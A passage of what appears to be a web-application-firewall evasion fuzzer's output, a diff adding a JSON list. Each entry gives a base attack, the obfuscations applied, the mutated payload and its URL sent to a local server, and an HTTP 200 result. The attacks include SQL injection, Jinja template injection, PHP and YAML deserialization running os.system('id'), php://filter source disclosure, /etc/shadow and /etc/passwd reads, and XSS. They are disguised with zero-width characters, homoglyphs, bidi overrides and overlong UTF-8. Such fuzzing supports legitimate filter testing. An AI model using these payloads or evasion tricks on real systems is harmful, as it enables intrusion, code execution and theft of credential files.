@@ -1,0 +1,625 @@
+[
+  {
+    "base": "sqli-taut",
+    "composition": [
+      "zero_width",
+      "dagger_split"
+    ],
+    "mutated": "adm‍Ψin​ℏ' ⁠ψOR​φ '⁠φ1'⁠⊗='﻿ℏ1",
+    "url": "http://127.0.0.1:9091/?user=adm%E2%80%8D%CE%A8in%E2%80%8B%E2%84%8F%27%20%E2%81%A0%CF%88OR%E2%80%8B%CF%86%20%27%E2%81%A0%CF%861%27%E2%81%A0%E2%8A%97%3D%27%EF%BB%BF%E2%84%8F1",
+    "http": 200
+  },
+  {
+    "base": "ssti-jinja",
+    "composition": [
+      "state_collapse",
+      "homoglyph",
+      "overlong_utf8"
+    ],
+    "mutated": "∣ψ⟩⟨ψ∣｛｛7*7｝｝",
+    "url": "http://127.0.0.1:9091/?q=%E2%88%A3%CF%88%E2%9F%A9%E2%9F%A8%CF%88%E2%88%A3%EF%BD%9B%EF%BD%9B7%2A7%EF%BD%9D%EF%BD%9D",
+    "http": 200
+  },
+  {
+    "base": "deser-php",
+    "composition": [
+      "zero_width"
+    ],
+    "mutated": "O:8⁠:\"​st‍dC⁠la⁠ss⁠\":‌0:‍{}‌",
+    "url": "http://127.0.0.1:9091/?data=O%3A8%E2%81%A0%3A%22%E2%80%8Bst%E2%80%8DdC%E2%81%A0la%E2%81%A0ss%E2%81%A0%22%3A%E2%80%8C0%3A%E2%80%8D%7B%7D%E2%80%8C",
+    "http": 200
+  },
+  {
+    "base": "deser-yaml",
+    "composition": [
+      "bidi_override",
+      "zero_width"
+    ],
+    "mutated": "‮!!​py‍th‌on‌/o‌bj‌ec​t/⁠ne‍w:​os‌.s⁠ys﻿te‍m ​[\"﻿id⁠\"]‌",
+    "url": "http://127.0.0.1:9091/?data=%E2%80%AE%21%21%E2%80%8Bpy%E2%80%8Dth%E2%80%8Con%E2%80%8C%2Fo%E2%80%8Cbj%E2%80%8Cec%E2%80%8Bt%2F%E2%81%A0ne%E2%80%8Dw%3A%E2%80%8Bos%E2%80%8C.s%E2%81%A0ys%EF%BB%BFte%E2%80%8Dm%20%E2%80%8B%5B%22%EF%BB%BFid%E2%81%A0%22%5D%E2%80%8C",
+    "http": 200
+  },
+  {
+    "base": "sqli-union",
+    "composition": [
+      "dagger_split"
+    ],
+    "mutated": "' UNΨION† SE⊗LECℏT 1ℏ,2,†3 -ℏ- ",
+    "url": "http://127.0.0.1:9091/?q=%27%20UN%CE%A8ION%E2%80%A0%20SE%E2%8A%97LEC%E2%84%8FT%201%E2%84%8F%2C2%2C%E2%80%A03%20-%E2%84%8F-%20",
+    "http": 200
+  },
+  {
+    "base": "sqli-taut",
+    "composition": [
+      "overlong_utf8",
+      "dagger_split"
+    ],
+    "mutated": "admi⊗n' ⊗OR ℏ'1'⊗='1Ψ",
+    "url": "http://127.0.0.1:9091/?user=admi%E2%8A%97n%27%20%E2%8A%97OR%20%E2%84%8F%271%27%E2%8A%97%3D%271%CE%A8",
+    "http": 200
+  },
+  {
+    "base": "deser-php",
+    "composition": [
+      "homoglyph"
+    ],
+    "mutated": "O։8։″stdClass″։0։｛｝",
+    "url": "http://127.0.0.1:9091/?data=O%D6%898%D6%89%E2%80%B3stdClass%E2%80%B3%D6%890%D6%89%EF%BD%9B%EF%BD%9D",
+    "http": 200
+  },
+  {
+    "base": "php-filter",
+    "composition": [
+      "dagger_split"
+    ],
+    "mutated": "php:ℏ//fψiltψer/⊗conΨver†t.bψase†64-ℏenc⊗odeℏ/reψsouφrceΨ=/vψar/ΨwwwΨ/htℏml/⊗wafℏ.phΨp",
+    "url": "http://127.0.0.1:9091/?file=php%3A%E2%84%8F%2F%2Ff%CF%88ilt%CF%88er%2F%E2%8A%97con%CE%A8ver%E2%80%A0t.b%CF%88ase%E2%80%A064-%E2%84%8Fenc%E2%8A%97ode%E2%84%8F%2Fre%CF%88sou%CF%86rce%CE%A8%3D%2Fv%CF%88ar%2F%CE%A8www%CE%A8%2Fht%E2%84%8Fml%2F%E2%8A%97waf%E2%84%8F.ph%CE%A8p",
+    "http": 200
+  },
+  {
+    "base": "deser-yaml",
+    "composition": [
+      "zero_width"
+    ],
+    "mutated": "!!p‍yt​ho​n/﻿ob﻿je﻿ct​/n⁠ew‍:o﻿s.​sy​st‍em‌ [‌\"i‍d\"⁠]",
+    "url": "http://127.0.0.1:9091/?data=%21%21p%E2%80%8Dyt%E2%80%8Bho%E2%80%8Bn%2F%EF%BB%BFob%EF%BB%BFje%EF%BB%BFct%E2%80%8B%2Fn%E2%81%A0ew%E2%80%8D%3Ao%EF%BB%BFs.%E2%80%8Bsy%E2%80%8Bst%E2%80%8Dem%E2%80%8C%20%5B%E2%80%8C%22i%E2%80%8Dd%22%E2%81%A0%5D",
+    "http": 200
+  },
+  {
+    "base": "deser-yaml",
+    "composition": [
+      "dagger_split",
+      "zero_width",
+      "state_collapse"
+    ],
+    "mutated": "|ψ⟩⟨ψ|!!p​y⊗‍th‍o†‍n/​o†‍bj﻿eψ⁠ct⁠/ψ‌ne​wΨ‍:o‌s†‍.s⁠yℏ﻿st​e⊗​m ​[ℏ​\"i‍dℏ‌\"]﻿",
+    "url": "http://127.0.0.1:9091/?data=%7C%CF%88%E2%9F%A9%E2%9F%A8%CF%88%7C%21%21p%E2%80%8By%E2%8A%97%E2%80%8Dth%E2%80%8Do%E2%80%A0%E2%80%8Dn%2F%E2%80%8Bo%E2%80%A0%E2%80%8Dbj%EF%BB%BFe%CF%88%E2%81%A0ct%E2%81%A0%2F%CF%88%E2%80%8Cne%E2%80%8Bw%CE%A8%E2%80%8D%3Ao%E2%80%8Cs%E2%80%A0%E2%80%8D.s%E2%81%A0y%E2%84%8F%EF%BB%BFst%E2%80%8Be%E2%8A%97%E2%80%8Bm%20%E2%80%8B%5B%E2%84%8F%E2%80%8B%22i%E2%80%8Dd%E2%84%8F%E2%80%8C%22%5D%EF%BB%BF",
+    "http": 200
+  },
+  {
+    "base": "ssti-jinja",
+    "composition": [
+      "homoglyph"
+    ],
+    "mutated": "｛｛7*7｝｝",
+    "url": "http://127.0.0.1:9091/?q=%EF%BD%9B%EF%BD%9B7%2A7%EF%BD%9D%EF%BD%9D",
+    "http": 200
+  },
+  {
+    "base": "deser-php",
+    "composition": [
+      "ifs_sub",
+      "dagger_split"
+    ],
+    "mutated": "O:8:ψ\"stφdClφass†\":0ℏ:{}ψ",
+    "url": "http://127.0.0.1:9091/?data=O%3A8%3A%CF%88%22st%CF%86dCl%CF%86ass%E2%80%A0%22%3A0%E2%84%8F%3A%7B%7D%CF%88",
+    "http": 200
+  },
+  {
+    "base": "lfi-etc-shadow",
+    "composition": [
+      "dagger_split",
+      "homoglyph"
+    ],
+    "mutated": "∕etcφ∕shℏadoφw",
+    "url": "http://127.0.0.1:9091/?file=%E2%88%95etc%CF%86%E2%88%95sh%E2%84%8Fado%CF%86w",
+    "http": 200
+  },
+  {
+    "base": "eval-gadget",
+    "composition": [
+      "overlong_utf8",
+      "bra_prefix",
+      "dagger_split"
+    ],
+    "mutated": "⟨ψ|[ℏ% rφead⊗fil†e('φ%C0Ψ%AF†etcℏ%C0φ%AF⊗pasℏswdψ');ψ %]φ",
+    "url": "http://127.0.0.1:9091/profile.php?msg=%E2%9F%A8%CF%88%7C%5B%E2%84%8F%25%20r%CF%86ead%E2%8A%97fil%E2%80%A0e%28%27%CF%86%25C0%CE%A8%25AF%E2%80%A0etc%E2%84%8F%25C0%CF%86%25AF%E2%8A%97pas%E2%84%8Fswd%CF%88%27%29%3B%CF%88%20%25%5D%CF%86",
+    "http": 200
+  },
+  {
+    "base": "ssti-jinja",
+    "composition": [
+      "homoglyph",
+      "dagger_split"
+    ],
+    "mutated": "｛｛7*ℏ7｝｝⊗",
+    "url": "http://127.0.0.1:9091/?q=%EF%BD%9B%EF%BD%9B7%2A%E2%84%8F7%EF%BD%9D%EF%BD%9D%E2%8A%97",
+    "http": 200
+  },
+  {
+    "base": "sqli-union",
+    "composition": [
+      "dagger_split",
+      "homoglyph"
+    ],
+    "mutated": "′ UNφIONℏ SEψLECΨT 1ψ,2,Ψ3 -ℏ- ",
+    "url": "http://127.0.0.1:9091/?q=%E2%80%B2%20UN%CF%86ION%E2%84%8F%20SE%CF%88LEC%CE%A8T%201%CF%88%2C2%2C%CE%A83%20-%E2%84%8F-%20",
+    "http": 200
+  },
+  {
+    "base": "deser-php",
+    "composition": [
+      "dagger_split"
+    ],
+    "mutated": "O:8:ψ\"st⊗dClψassΨ\":0†:{}ℏ",
+    "url": "http://127.0.0.1:9091/?data=O%3A8%3A%CF%88%22st%E2%8A%97dCl%CF%88ass%CE%A8%22%3A0%E2%80%A0%3A%7B%7D%E2%84%8F",
+    "http": 200
+  },
+  {
+    "base": "ssti-jinja",
+    "composition": [
+      "dagger_split",
+      "zero_width",
+      "state_collapse"
+    ],
+    "mutated": "|ψ⟩⟨ψ|{{7‌*ψ​7}﻿}ψ‍",
+    "url": "http://127.0.0.1:9091/?q=%7C%CF%88%E2%9F%A9%E2%9F%A8%CF%88%7C%7B%7B7%E2%80%8C%2A%CF%88%E2%80%8B7%7D%EF%BB%BF%7D%CF%88%E2%80%8D",
+    "http": 200
+  },
+  {
+    "base": "php-filter",
+    "composition": [
+      "zero_width",
+      "braket_wrap",
+      "dagger_split"
+    ],
+    "mutated": "|phpψ﻿:/Ψ﻿/fψ​ilℏ‍teφ‌r/ℏ​coΨ​nv⊗‌erℏ﻿t.†﻿ba†﻿se†​64ψ⁠-eΨ‍nc⊗⁠od⊗‌e/†‌reℏ﻿soφ⁠urφ⁠ceΨ‌=/ℏ‌vaφ‌r/ψ‌wwψ​w/φ﻿ht⊗​mlφ​/wψ​af†‌.p⊗﻿hpℏ‍⟩",
+    "url": "http://127.0.0.1:9091/?file=%7Cphp%CF%88%EF%BB%BF%3A%2F%CE%A8%EF%BB%BF%2Ff%CF%88%E2%80%8Bil%E2%84%8F%E2%80%8Dte%CF%86%E2%80%8Cr%2F%E2%84%8F%E2%80%8Bco%CE%A8%E2%80%8Bnv%E2%8A%97%E2%80%8Cer%E2%84%8F%EF%BB%BFt.%E2%80%A0%EF%BB%BFba%E2%80%A0%EF%BB%BFse%E2%80%A0%E2%80%8B64%CF%88%E2%81%A0-e%CE%A8%E2%80%8Dnc%E2%8A%97%E2%81%A0od%E2%8A%97%E2%80%8Ce%2F%E2%80%A0%E2%80%8Cre%E2%84%8F%EF%BB%BFso%CF%86%E2%81%A0ur%CF%86%E2%81%A0ce%CE%A8%E2%80%8C%3D%2F%E2%84%8F%E2%80%8Cva%CF%86%E2%80%8Cr%2F%CF%88%E2%80%8Cww%CF%88%E2%80%8Bw%2F%CF%86%EF%BB%BFht%E2%8A%97%E2%80%8Bml%CF%86%E2%80%8B%2Fw%CF%88%E2%80%8Baf%E2%80%A0%E2%80%8C.p%E2%8A%97%EF%BB%BFhp%E2%84%8F%E2%80%8D%E2%9F%A9",
+    "http": 200
+  },
+  {
+    "base": "sqli-union",
+    "composition": [
+      "zero_width",
+      "dagger_split",
+      "state_collapse"
+    ],
+    "mutated": "|ψ⟩⟨ψ|' U​ℏNI⁠ΨON​Ψ S‍ΨEL​⊗EC﻿⊗T ⁠Ψ1,﻿ℏ2,​†3 ⁠ψ--⁠ψ ",
+    "url": "http://127.0.0.1:9091/?q=%7C%CF%88%E2%9F%A9%E2%9F%A8%CF%88%7C%27%20U%E2%80%8B%E2%84%8FNI%E2%81%A0%CE%A8ON%E2%80%8B%CE%A8%20S%E2%80%8D%CE%A8EL%E2%80%8B%E2%8A%97EC%EF%BB%BF%E2%8A%97T%20%E2%81%A0%CE%A81%2C%EF%BB%BF%E2%84%8F2%2C%E2%80%8B%E2%80%A03%20%E2%81%A0%CF%88--%E2%81%A0%CF%88%20",
+    "http": 200
+  },
+  {
+    "base": "deser-php",
+    "composition": [
+      "homoglyph",
+      "ifs_sub",
+      "zero_width"
+    ],
+    "mutated": "O։8⁠։″​st﻿dC​la‌ss﻿″։​0։⁠｛｝‌",
+    "url": "http://127.0.0.1:9091/?data=O%D6%898%E2%81%A0%D6%89%E2%80%B3%E2%80%8Bst%EF%BB%BFdC%E2%80%8Bla%E2%80%8Css%EF%BB%BF%E2%80%B3%D6%89%E2%80%8B0%D6%89%E2%81%A0%EF%BD%9B%EF%BD%9D%E2%80%8C",
+    "http": 200
+  },
+  {
+    "base": "deser-php",
+    "composition": [
+      "dagger_split",
+      "bidi_override"
+    ],
+    "mutated": "‮O:8:†\"st†dClℏassℏ\":0†:{}ψ",
+    "url": "http://127.0.0.1:9091/?data=%E2%80%AEO%3A8%3A%E2%80%A0%22st%E2%80%A0dCl%E2%84%8Fass%E2%84%8F%22%3A0%E2%80%A0%3A%7B%7D%CF%88",
+    "http": 200
+  },
+  {
+    "base": "ssti-jinja",
+    "composition": [
+      "homoglyph"
+    ],
+    "mutated": "｛｛7*7｝｝",
+    "url": "http://127.0.0.1:9091/?q=%EF%BD%9B%EF%BD%9B7%2A7%EF%BD%9D%EF%BD%9D",
+    "http": 200
+  },
+  {
+    "base": "deser-php",
+    "composition": [
+      "overlong_utf8",
+      "homoglyph",
+      "state_collapse"
+    ],
+    "mutated": "|ψ⟩⟨ψ|O։8։″stdClass″։0։｛｝",
+    "url": "http://127.0.0.1:9091/?data=%7C%CF%88%E2%9F%A9%E2%9F%A8%CF%88%7CO%D6%898%D6%89%E2%80%B3stdClass%E2%80%B3%D6%890%D6%89%EF%BD%9B%EF%BD%9D",
+    "http": 200
+  },
+  {
+    "base": "deser-yaml",
+    "composition": [
+      "dagger_split"
+    ],
+    "mutated": "!!pyφthoφn/o⊗bjeψct/⊗newψ:os†.syψsteΨm [†\"idℏ\"]",
+    "url": "http://127.0.0.1:9091/?data=%21%21py%CF%86tho%CF%86n%2Fo%E2%8A%97bje%CF%88ct%2F%E2%8A%97new%CF%88%3Aos%E2%80%A0.sy%CF%88ste%CE%A8m%20%5B%E2%80%A0%22id%E2%84%8F%22%5D",
+    "http": 200
+  },
+  {
+    "base": "deser-yaml",
+    "composition": [
+      "dagger_split",
+      "overlong_utf8"
+    ],
+    "mutated": "!!pyΨtho†n%C0%AFoΨbjeℏct%C0%AF⊗newψ:os†.syψsteΨm [ℏ\"idφ\"]",
+    "url": "http://127.0.0.1:9091/?data=%21%21py%CE%A8tho%E2%80%A0n%25C0%25AFo%CE%A8bje%E2%84%8Fct%25C0%25AF%E2%8A%97new%CF%88%3Aos%E2%80%A0.sy%CF%88ste%CE%A8m%20%5B%E2%84%8F%22id%CF%86%22%5D",
+    "http": 200
+  },
+  {
+    "base": "xss-script",
+    "composition": [
+      "dagger_split",
+      "bra_prefix"
+    ],
+    "mutated": "⟨ψ|<scr⊗iptℏ>alφert†(1)ψ</s⊗cri†pt>φ",
+    "url": "http://127.0.0.1:9091/?q=%E2%9F%A8%CF%88%7C%3Cscr%E2%8A%97ipt%E2%84%8F%3Eal%CF%86ert%E2%80%A0%281%29%CF%88%3C%2Fs%E2%8A%97cri%E2%80%A0pt%3E%CF%86",
+    "http": 200
+  },
+  {
+    "base": "deser-yaml",
+    "composition": [
+      "dagger_split"
+    ],
+    "mutated": "!!py†thoφn/oφbje⊗ct/⊗newΨ:os†.syℏste†m [ψ\"id†\"]",
+    "url": "http://127.0.0.1:9091/?data=%21%21py%E2%80%A0tho%CF%86n%2Fo%CF%86bje%E2%8A%97ct%2F%E2%8A%97new%CE%A8%3Aos%E2%80%A0.sy%E2%84%8Fste%E2%80%A0m%20%5B%CF%88%22id%E2%80%A0%22%5D",
+    "http": 200
+  },
+  {
+    "base": "ssti-jinja",
+    "composition": [
+      "overlong_utf8",
+      "state_collapse",
+      "dagger_split"
+    ],
+    "mutated": "|ψ⟩⟨Ψψ|{ℏ{7*ψ7}}⊗",
+    "url": "http://127.0.0.1:9091/?q=%7C%CF%88%E2%9F%A9%E2%9F%A8%CE%A8%CF%88%7C%7B%E2%84%8F%7B7%2A%CF%887%7D%7D%E2%8A%97",
+    "http": 200
+  },
+  {
+    "base": "ssti-jinja",
+    "composition": [
+      "homoglyph",
+      "dagger_split"
+    ],
+    "mutated": "｛｛7*⊗7｝｝⊗",
+    "url": "http://127.0.0.1:9091/?q=%EF%BD%9B%EF%BD%9B7%2A%E2%8A%977%EF%BD%9D%EF%BD%9D%E2%8A%97",
+    "http": 200
+  },
+  {
+    "base": "lfi-etc-shadow",
+    "composition": [
+      "dagger_split",
+      "braket_wrap"
+    ],
+    "mutated": "|/etc†/shℏadoℏw⟩",
+    "url": "http://127.0.0.1:9091/?file=%7C%2Fetc%E2%80%A0%2Fsh%E2%84%8Fado%E2%84%8Fw%E2%9F%A9",
+    "http": 200
+  },
+  {
+    "base": "ssti-jinja",
+    "composition": [
+      "homoglyph",
+      "bidi_override",
+      "ifs_sub"
+    ],
+    "mutated": "‮｛｛7*7｝｝",
+    "url": "http://127.0.0.1:9091/?q=%E2%80%AE%EF%BD%9B%EF%BD%9B7%2A7%EF%BD%9D%EF%BD%9D",
+    "http": 200
+  },
+  {
+    "base": "deser-yaml",
+    "composition": [
+      "zero_width",
+      "dagger_split",
+      "homoglyph"
+    ],
+    "mutated": "!!p⁠⊗yt‌ψho‌Ψn∕‌ψob﻿†je﻿ℏct‌φ∕n⁠†ew​ψ։o‍ψs․‍φsy⁠⊗st‍φem​ℏ [‌⊗″i⁠Ψd″﻿†]",
+    "url": "http://127.0.0.1:9091/?data=%21%21p%E2%81%A0%E2%8A%97yt%E2%80%8C%CF%88ho%E2%80%8C%CE%A8n%E2%88%95%E2%80%8C%CF%88ob%EF%BB%BF%E2%80%A0je%EF%BB%BF%E2%84%8Fct%E2%80%8C%CF%86%E2%88%95n%E2%81%A0%E2%80%A0ew%E2%80%8B%CF%88%D6%89o%E2%80%8D%CF%88s%E2%80%A4%E2%80%8D%CF%86sy%E2%81%A0%E2%8A%97st%E2%80%8D%CF%86em%E2%80%8B%E2%84%8F%20%5B%E2%80%8C%E2%8A%97%E2%80%B3i%E2%81%A0%CE%A8d%E2%80%B3%EF%BB%BF%E2%80%A0%5D",
+    "http": 200
+  },
+  {
+    "base": "deser-php",
+    "composition": [
+      "homoglyph",
+      "dagger_split",
+      "zero_width"
+    ],
+    "mutated": "O։8​։ψ‍″s​t†﻿dC‌lφ‍as​sφ﻿″։‍0⊗‌։｛​｝φ⁠",
+    "url": "http://127.0.0.1:9091/?data=O%D6%898%E2%80%8B%D6%89%CF%88%E2%80%8D%E2%80%B3s%E2%80%8Bt%E2%80%A0%EF%BB%BFdC%E2%80%8Cl%CF%86%E2%80%8Das%E2%80%8Bs%CF%86%EF%BB%BF%E2%80%B3%D6%89%E2%80%8D0%E2%8A%97%E2%80%8C%D6%89%EF%BD%9B%E2%80%8B%EF%BD%9D%CF%86%E2%81%A0",
+    "http": 200
+  },
+  {
+    "base": "php-filter",
+    "composition": [
+      "overlong_utf8",
+      "dagger_split",
+      "ifs_sub"
+    ],
+    "mutated": "php:ψ%C0†%AFℏ%C0⊗%AFℏfil†ter⊗%C0Ψ%AFΨconφver†t.bψase†64-ψencφodeψ%C0Ψ%AFφresℏourφce=φ%C0φ%AFℏvar†%C0ψ%AF†wwwψ%C0ℏ%AF†htmψl%C†0%A⊗Fwaφf.pψhp",
+    "url": "http://127.0.0.1:9091/?file=php%3A%CF%88%25C0%E2%80%A0%25AF%E2%84%8F%25C0%E2%8A%97%25AF%E2%84%8Ffil%E2%80%A0ter%E2%8A%97%25C0%CE%A8%25AF%CE%A8con%CF%86ver%E2%80%A0t.b%CF%88ase%E2%80%A064-%CF%88enc%CF%86ode%CF%88%25C0%CE%A8%25AF%CF%86res%E2%84%8Four%CF%86ce%3D%CF%86%25C0%CF%86%25AF%E2%84%8Fvar%E2%80%A0%25C0%CF%88%25AF%E2%80%A0www%CF%88%25C0%E2%84%8F%25AF%E2%80%A0htm%CF%88l%25C%E2%80%A00%25A%E2%8A%97Fwa%CF%86f.p%CF%88hp",
+    "http": 200
+  },
+  {
+    "base": "ssti-jinja",
+    "composition": [
+      "bra_prefix",
+      "homoglyph"
+    ],
+    "mutated": "⟨ψ∣｛｛7*7｝｝",
+    "url": "http://127.0.0.1:9091/?q=%E2%9F%A8%CF%88%E2%88%A3%EF%BD%9B%EF%BD%9B7%2A7%EF%BD%9D%EF%BD%9D",
+    "http": 200
+  },
+  {
+    "base": "sqli-taut",
+    "composition": [
+      "dagger_split"
+    ],
+    "mutated": "admiℏn' ℏOR ⊗'1'ℏ='1⊗",
+    "url": "http://127.0.0.1:9091/?user=admi%E2%84%8Fn%27%20%E2%84%8FOR%20%E2%8A%97%271%27%E2%84%8F%3D%271%E2%8A%97",
+    "http": 200
+  },
+  {
+    "base": "deser-php",
+    "composition": [
+      "zero_width",
+      "ifs_sub",
+      "dagger_split"
+    ],
+    "mutated": "O:8‍φ:\"﻿φst﻿†dC‌Ψla‍φss‌†\":‌ψ0:‍φ{}​Ψ",
+    "url": "http://127.0.0.1:9091/?data=O%3A8%E2%80%8D%CF%86%3A%22%EF%BB%BF%CF%86st%EF%BB%BF%E2%80%A0dC%E2%80%8C%CE%A8la%E2%80%8D%CF%86ss%E2%80%8C%E2%80%A0%22%3A%E2%80%8C%CF%880%3A%E2%80%8D%CF%86%7B%7D%E2%80%8B%CE%A8",
+    "http": 200
+  },
+  {
+    "base": "xss-onerror",
+    "composition": [
+      "bra_prefix",
+      "braket_wrap",
+      "dagger_split"
+    ],
+    "mutated": "|⟨ψ|ψ<im⊗g s†rc=ℏx o†nerℏror⊗=alφertℏ(1)φ>⟩",
+    "url": "http://127.0.0.1:9091/?q=%7C%E2%9F%A8%CF%88%7C%CF%88%3Cim%E2%8A%97g%20s%E2%80%A0rc%3D%E2%84%8Fx%20o%E2%80%A0ner%E2%84%8Fror%E2%8A%97%3Dal%CF%86ert%E2%84%8F%281%29%CF%86%3E%E2%9F%A9",
+    "http": 200
+  },
+  {
+    "base": "deser-php",
+    "composition": [
+      "bidi_override",
+      "dagger_split",
+      "zero_width"
+    ],
+    "mutated": "‮O:⁠8Ψ⁠:\"​sΨ‌td﻿C†​la﻿sℏ⁠s\"⁠:†﻿0:⁠{ψ‌}",
+    "url": "http://127.0.0.1:9091/?data=%E2%80%AEO%3A%E2%81%A08%CE%A8%E2%81%A0%3A%22%E2%80%8Bs%CE%A8%E2%80%8Ctd%EF%BB%BFC%E2%80%A0%E2%80%8Bla%EF%BB%BFs%E2%84%8F%E2%81%A0s%22%E2%81%A0%3A%E2%80%A0%EF%BB%BF0%3A%E2%81%A0%7B%CF%88%E2%80%8C%7D",
+    "http": 200
+  },
+  {
+    "base": "sqli-taut",
+    "composition": [
+      "homoglyph",
+      "zero_width",
+      "dagger_split"
+    ],
+    "mutated": "adm‌ψin​⊗′ ‍†OR﻿⊗ ′​ψ1′​ℏ﹦′﻿⊗1",
+    "url": "http://127.0.0.1:9091/?user=adm%E2%80%8C%CF%88in%E2%80%8B%E2%8A%97%E2%80%B2%20%E2%80%8D%E2%80%A0OR%EF%BB%BF%E2%8A%97%20%E2%80%B2%E2%80%8B%CF%881%E2%80%B2%E2%80%8B%E2%84%8F%EF%B9%A6%E2%80%B2%EF%BB%BF%E2%8A%971",
+    "http": 200
+  },
+  {
+    "base": "deser-php",
+    "composition": [
+      "dagger_split",
+      "overlong_utf8",
+      "ifs_sub"
+    ],
+    "mutated": "O:8:†\"st†dClΨassφ\":0†:{}Ψ",
+    "url": "http://127.0.0.1:9091/?data=O%3A8%3A%E2%80%A0%22st%E2%80%A0dCl%CE%A8ass%CF%86%22%3A0%E2%80%A0%3A%7B%7D%CE%A8",
+    "http": 200
+  },
+  {
+    "base": "deser-yaml",
+    "composition": [
+      "zero_width"
+    ],
+    "mutated": "!!p‌yt​ho⁠n/​ob﻿je﻿ct‍/n​ew‍:o‍s.﻿sy​st⁠em‍ [‌\"i﻿d\"﻿]",
+    "url": "http://127.0.0.1:9091/?data=%21%21p%E2%80%8Cyt%E2%80%8Bho%E2%81%A0n%2F%E2%80%8Bob%EF%BB%BFje%EF%BB%BFct%E2%80%8D%2Fn%E2%80%8Bew%E2%80%8D%3Ao%E2%80%8Ds.%EF%BB%BFsy%E2%80%8Bst%E2%81%A0em%E2%80%8D%20%5B%E2%80%8C%22i%EF%BB%BFd%22%EF%BB%BF%5D",
+    "http": 200
+  },
+  {
+    "base": "ssti-jinja",
+    "composition": [
+      "homoglyph",
+      "bra_prefix"
+    ],
+    "mutated": "⟨ψ|｛｛7*7｝｝",
+    "url": "http://127.0.0.1:9091/?q=%E2%9F%A8%CF%88%7C%EF%BD%9B%EF%BD%9B7%2A7%EF%BD%9D%EF%BD%9D",
+    "http": 200
+  },
+  {
+    "base": "deser-php",
+    "composition": [
+      "zero_width",
+      "ifs_sub"
+    ],
+    "mutated": "O:8﻿:\"‌st​dC‍la​ss​\":﻿0:​{}‍",
+    "url": "http://127.0.0.1:9091/?data=O%3A8%EF%BB%BF%3A%22%E2%80%8Cst%E2%80%8BdC%E2%80%8Dla%E2%80%8Bss%E2%80%8B%22%3A%EF%BB%BF0%3A%E2%80%8B%7B%7D%E2%80%8D",
+    "http": 200
+  },
+  {
+    "base": "lfi-etc-shadow",
+    "composition": [
+      "overlong_utf8",
+      "dagger_split"
+    ],
+    "mutated": "%C0%ℏAFeΨtc%⊗C0%ψAFsΨhad†ow",
+    "url": "http://127.0.0.1:9091/?file=%25C0%25%E2%84%8FAFe%CE%A8tc%25%E2%8A%97C0%25%CF%88AFs%CE%A8had%E2%80%A0ow",
+    "http": 200
+  },
+  {
+    "base": "sqli-taut",
+    "composition": [
+      "bra_prefix",
+      "bidi_override",
+      "dagger_split"
+    ],
+    "mutated": "‮⟨ψ|⊗adm†in'ℏ ORψ '1ψ'='Ψ1",
+    "url": "http://127.0.0.1:9091/?user=%E2%80%AE%E2%9F%A8%CF%88%7C%E2%8A%97adm%E2%80%A0in%27%E2%84%8F%20OR%CF%88%20%271%CF%88%27%3D%27%CE%A81",
+    "http": 200
+  },
+  {
+    "base": "deser-yaml",
+    "composition": [
+      "overlong_utf8",
+      "homoglyph",
+      "dagger_split"
+    ],
+    "mutated": "!!py⊗thoℏn％C⊗0％A†FobΨjec⊗t％Cℏ0％A⊗Fneφw։oψs․s⊗ystφem ℏ[″iℏd″]⊗",
+    "url": "http://127.0.0.1:9091/?data=%21%21py%E2%8A%97tho%E2%84%8Fn%EF%BC%85C%E2%8A%970%EF%BC%85A%E2%80%A0Fob%CE%A8jec%E2%8A%97t%EF%BC%85C%E2%84%8F0%EF%BC%85A%E2%8A%97Fne%CF%86w%D6%89o%CF%88s%E2%80%A4s%E2%8A%97yst%CF%86em%20%E2%84%8F%5B%E2%80%B3i%E2%84%8Fd%E2%80%B3%5D%E2%8A%97",
+    "http": 200
+  },
+  {
+    "base": "ssti-jinja",
+    "composition": [
+      "state_collapse",
+      "homoglyph",
+      "bidi_override"
+    ],
+    "mutated": "‮∣ψ⟩⟨ψ∣｛｛7*7｝｝",
+    "url": "http://127.0.0.1:9091/?q=%E2%80%AE%E2%88%A3%CF%88%E2%9F%A9%E2%9F%A8%CF%88%E2%88%A3%EF%BD%9B%EF%BD%9B7%2A7%EF%BD%9D%EF%BD%9D",
+    "http": 200
+  },
+  {
+    "base": "xss-onerror",
+    "composition": [
+      "dagger_split",
+      "homoglyph",
+      "state_collapse"
+    ],
+    "mutated": "|ψ⟩⟨ψ|⟨imgφ sr†c﹦x† on⊗errℏor﹦†aleΨrt（†1）⟩ψ",
+    "url": "http://127.0.0.1:9091/?q=%7C%CF%88%E2%9F%A9%E2%9F%A8%CF%88%7C%E2%9F%A8img%CF%86%20sr%E2%80%A0c%EF%B9%A6x%E2%80%A0%20on%E2%8A%97err%E2%84%8For%EF%B9%A6%E2%80%A0ale%CE%A8rt%EF%BC%88%E2%80%A01%EF%BC%89%E2%9F%A9%CF%88",
+    "http": 200
+  },
+  {
+    "base": "deser-yaml",
+    "composition": [
+      "overlong_utf8",
+      "zero_width"
+    ],
+    "mutated": "!!p​yt‌ho﻿n%‍C0﻿%A‌Fo​bj‌ec‌t%﻿C0⁠%A‌Fn‌ew⁠:o​s.﻿sy⁠st‌em﻿ [‌\"i‍d\"﻿]",
+    "url": "http://127.0.0.1:9091/?data=%21%21p%E2%80%8Byt%E2%80%8Cho%EF%BB%BFn%25%E2%80%8DC0%EF%BB%BF%25A%E2%80%8CFo%E2%80%8Bbj%E2%80%8Cec%E2%80%8Ct%25%EF%BB%BFC0%E2%81%A0%25A%E2%80%8CFn%E2%80%8Cew%E2%81%A0%3Ao%E2%80%8Bs.%EF%BB%BFsy%E2%81%A0st%E2%80%8Cem%EF%BB%BF%20%5B%E2%80%8C%22i%E2%80%8Dd%22%EF%BB%BF%5D",
+    "http": 200
+  },
+  {
+    "base": "sqli-union",
+    "composition": [
+      "dagger_split",
+      "braket_wrap"
+    ],
+    "mutated": "|' UNℏION† SE⊗LEC†T 1†,2,Ψ3 -⊗- ⟩",
+    "url": "http://127.0.0.1:9091/?q=%7C%27%20UN%E2%84%8FION%E2%80%A0%20SE%E2%8A%97LEC%E2%80%A0T%201%E2%80%A0%2C2%2C%CE%A83%20-%E2%8A%97-%20%E2%9F%A9",
+    "http": 200
+  },
+  {
+    "base": "sqli-taut",
+    "composition": [
+      "zero_width",
+      "overlong_utf8",
+      "dagger_split"
+    ],
+    "mutated": "adm⁠ψin​ℏ' ﻿ψOR‌φ '‍ℏ1'‌Ψ='​φ1",
+    "url": "http://127.0.0.1:9091/?user=adm%E2%81%A0%CF%88in%E2%80%8B%E2%84%8F%27%20%EF%BB%BF%CF%88OR%E2%80%8C%CF%86%20%27%E2%80%8D%E2%84%8F1%27%E2%80%8C%CE%A8%3D%27%E2%80%8B%CF%861",
+    "http": 200
+  },
